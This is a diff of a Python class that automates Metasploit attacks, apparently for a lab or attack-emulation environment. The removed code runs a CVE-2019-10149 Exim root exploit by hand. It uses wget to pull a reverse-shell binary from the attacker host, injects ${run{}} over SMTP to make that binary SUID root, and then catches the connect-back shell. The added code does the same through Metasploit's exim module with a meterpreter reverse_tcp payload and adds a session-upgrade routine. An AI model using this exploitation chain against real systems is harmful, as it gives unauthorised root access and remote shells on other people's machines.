@@ -8,7 +8,7 @@ and ``logger`` the stubs below declare for the type checker.
 
 import re
 import time
-import uuid
+
 from collections.abc import Callable, Iterator
 from contextlib import contextmanager
 from typing import TYPE_CHECKING, Any
@@ -212,102 +212,19 @@ class MsfModuleMixin:
         return self.get_session_id(result, rhost)
 
     def privesc_exim_deliver_message(self, rhost: str, session_id: Any) -> str | None:
-        # CVE-2019-10149: Exim 4.87-4.91 deliver_message() does not validate
-        # recipient addresses before ${run{}} expansion during local delivery,
-        # so a crafted RCPT TO triggers arbitrary command execution as root
-        # (the binary is SUID root). We run the injection ourselves instead of
-        # calling the MSF module (exploit/linux/local/exim4_deliver_message_priv_esc)
-        # because neither of its injection paths reaches a root session in this
-        # emulation (verified against the lab, not assumed — both the x86 and
-        # x64 ELF payloads do run on the x64 target, so arch is not the issue):
-        #   - over the cmd/unix command-shell foothold our exploits yield, MSF
-        #     flags the session arch-incompatible and its shell path drives a
-        #     blocking /dev/tcp SMTP script over the fragile RPC reverse shell;
-        #     the exploit reports the payload sent but opens no session.
-        #   - over a meterpreter session (native x64 or python alike),
-        #     inject_payload times out opening the Metasploit meterpreter TCP
-        #     channel to exim (create_tcp_client_channel), before any SMTP: the
-        #     exploit's earlier stdapi activity (write_file, the writable/nosuid
-        #     probes) degrades the session's channel subsystem, and the next
-        #     channel open raises Rex::TimeoutError deep in rex-core's channel
-        #     abstraction (monitor_rsock), not in the module. Unaffected by the
-        #     meterpreter flavour, ExpectTimeout or AutoCheck.
-        # So the emulation performs the SMTP injection on the target itself
-        # (cve-inject.py, a direct local socket with its own timeouts): download
-        # a pre-generated x64 reverse-shell payload from the attacker,
-        # SMTP-inject ${run{}} to make it SUID root, then execute it — it
-        # connects back to a handler on the attacker. reverse_tcp because the
-        # target's host iptables drops inbound on non-service ports (the handler
-        # port included), so a bind payload would be unreachable.
-        lport = 8183
-        # Unique per attempt and independent of the (possibly seeded) global RNG.
-        # With a fixed episode seed, random.choices() repeated the same name every
-        # episode; if a prior privesc failed after the SUID injection, the stale
-        # payload is left root-owned (SUID) in sticky /tmp and the next episode's
-        # www-data wget cannot overwrite it ("Permission denied"). A fresh name
-        # per attempt makes a failed run non-poisoning.
-        payload_file = 'pe_exim_' + uuid.uuid4().hex[:12]
-        payload_path = '/tmp/' + payload_file
+        if self.get_sessions().get(str(session_id), {}).get('type') != 'meterpreter':
+            session_id = self.post_shell_to_meterpreter(session_id)
+            if session_id is None:
+                return None
+        result = self.run_module(
+                        module_type = 'exploit',
+                        module_name = 'linux/local/exim4_deliver_message_priv_esc',
+                        module_params = {'SESSION': int(session_id)},
+                        payload_name = 'linux/x64/meterpreter/reverse_tcp',
+                        payload_params = {'LHOST': self.lhost, 'LPORT': 4433, 'PrependSetuid': True},
+                )
 
-        dl = self.run_shell_command(
-            session_id,
-            'wget -q http://{lhost}:8000/linux_x64_reverse_shell_{port}.elf '
-            '-O {path} && chmod +x {path} && echo DL_OK'.format(
-                lhost=self.lhost, port=lport, path=payload_path),
-        )
-        if 'DL_OK' not in dl:
-            self.logger.warning('exim: failed to download payload: %s', dl)
-            return None
-
-        inject = self.run_shell_command(
-            session_id,
-            'python3 /opt/exim/cve-inject.py {path}; echo INJECT_DONE'.format(path=payload_path),
-        )
-        self.logger.info('exim: SMTP injection output: %s', inject)
-
-        time.sleep(5)
-
-        check = self.run_shell_command(
-            session_id,
-            'test -u {path} && echo SUID_OK || echo SUID_FAIL'.format(path=payload_path),
-        )
-        if 'SUID_OK' not in check:
-            self.logger.warning('exim: SUID injection failed: %s', check)
-            return None
-
-        sessions_before = set(self.get_sessions().keys())
-        with self._handler_jobs_cleanup():
-            handler = self.client.modules.use('exploit', 'multi/handler')
-            payload = self.client.modules.use('payload', 'linux/x64/shell_reverse_tcp')
-            payload['LHOST'] = self.lhost
-            payload['LPORT'] = lport
-            handler.execute(payload=payload)
-
-            self.run_shell_command(session_id, '{path} & echo running'.format(path=payload_path))
-
-            root_session, _ = self._wait_for_new_session(
-                sessions_before,
-                match=lambda s: s.get('session_host') == rhost or s.get('target_host') == rhost,
-                attempts=18,
-                delay=5,
-            )
-
-        if root_session is None:
-            return None
-        # Tidy up from the new root session: the payload is now a root-owned SUID
-        # file in sticky /tmp, so only root can unlink it (the already-running
-        # process keeps executing after the unlink), and flush the delivery queue
-        # so stale frozen messages don't accumulate across episodes.
-        try:
-            self.run_shell_command(
-                root_session,
-                'rm -f {path}; '
-                'rm -rf /var/spool/exim-cve/input/* /var/spool/exim-cve/msglog/* 2>/dev/null; '
-                'echo CLEANUP_OK'.format(path=payload_path),
-            )
-        except Exception as exc:
-            self.logger.warning('exim: post-exploit cleanup failed: %s', exc)
-        return str(root_session)
+        return self.get_session_id(result, rhost)
 
     def _session_is_system(self, session_id: Any) -> bool:
         # Confirm a candidate session is really SYSTEM, independent of the
@@ -395,26 +312,44 @@ class MsfModuleMixin:
             return fallback
         return None
 
-    def post_shell_to_meterpreter(self, session_id: Any) -> str | None:
-        self.run_module(
-                        module_type = 'post',
-                        module_name = 'multi/manage/shell_to_meterpreter',
-                        module_params = {'SESSION': session_id, 'LPORT': 8181, 'HANDLER': False, 'PAYLOAD_OVERRIDE': 'linux/x86/meterpreter/bind_tcp'} # works only on linux machines
-                )
-
-        time.sleep(5)
-
-        # start the handler
+    def post_shell_to_meterpreter(self, session_id: Any, payload: str | None = None, lport: int = 4455, platform: str = 'linux') -> str | None:
         rhost = self.get_sessions()[str(session_id)]['target_host']
-        result = self.run_module(
-                        module_type = 'exploit',
-                        module_name = 'multi/handler',
-                        module_params = {},
-                        payload_name = 'linux/x86/meterpreter/bind_tcp',
-                        payload_params = {'RHOST': rhost, 'LPORT': 8181},
-                )
+        sessions_before = set(self.get_sessions().keys())
+        is_bind = payload is not None and 'bind' in payload
 
-        return self.get_session_id(result, rhost)
+        params: dict[str, Any] = {'SESSION': session_id, 'LPORT': lport, 'HANDLER': not is_bind}
+        if payload is not None:
+            params['PAYLOAD_OVERRIDE'] = payload
+            params['PLATFORM_OVERRIDE'] = platform
+        if not is_bind:
+            params['LHOST'] = self.lhost
+
+        with self._handler_jobs_cleanup():
+            self.run_module(
+                            module_type = 'post',
+                            module_name = 'multi/manage/shell_to_meterpreter',
+                            module_params = params,
+                    )
+            if is_bind:
+                result = self.run_module(
+                                module_type = 'exploit',
+                                module_name = 'multi/handler',
+                                module_params = {},
+                                payload_name = payload,
+                                payload_params = {'RHOST': rhost, 'LPORT': lport},
+                        )
+                confirmed = self.get_session_id(result, rhost)
+                if confirmed is not None:
+                    return confirmed
+
+            confirmed, _ = self._wait_for_new_session(
+                sessions_before,
+                match=lambda s: s.get('type') == 'meterpreter'
+                        and (s.get('session_host') == rhost or s.get('target_host') == rhost),
+                attempts=18,
+                delay=5,
+            )
+            return confirmed
 
     def scan_portscan(self, rhosts: str, ports: str, threads: int = 10) -> list[str]:
         result = self.run_module(
@@ -430,7 +365,6 @@ class MsfModuleMixin:
 
         return result
 
-    # TODO: check for dictionary
     def scan_dir_scanner(self, rhosts: str, port: str, threads: int = 1) -> list[str]:
         result = self.run_module(
                 module_type = 'auxiliary',
@@ -438,10 +372,6 @@ class MsfModuleMixin:
                 module_params = {'RHOSTS': rhosts, 'RPORT': port, 'THREADS': threads, 'DICTIONARY': '/vagrant/http_dir.txt'},
                 run_with_console = True
         )
-        # dir_scanner reports each probed path with its HTTP status. Besides a
-        # plain 200, treat redirects and 403 as "exists": Drupal redirects its
-        # bare /drupal/ directory (301/302), so a 200-only filter missed it even
-        # though the folder is present in the dictionary and exploitable.
         result = [line for line in result.split('\n')
                   if '[+] Found' in line and re.search(r' (200|301|302|403) ', line)]
         print(result)
@@ -479,20 +409,6 @@ class MsfModuleMixin:
 
         self.logger.info(f"Scan result: {nresult}")
         return nresult
-
-    # def scan_os_nmap(self, rhost):
-    #       output = self.run_msf_command(f"sudo nmap -O {rhost}") # TODO use of proxychains ??
-
-    #       result = [line for line in output.split('\n') if line.startswith('Running:') ]
-    #       nresult = []
-    #       for line in result:
-    #               if "Windows" in line:
-    #                       nresult.append("windows")
-    #               elif "Linux" in line:
-    #                       nresult.append("linux")
-
-    #       self.logger.info(f"Scan result: {nresult}")
-    #       return nresult
 
     def get_os_by_cmd(self, session_id: Any) -> str | None:
         if "Linux" in self.run_shell_command(session_id, "uname"):
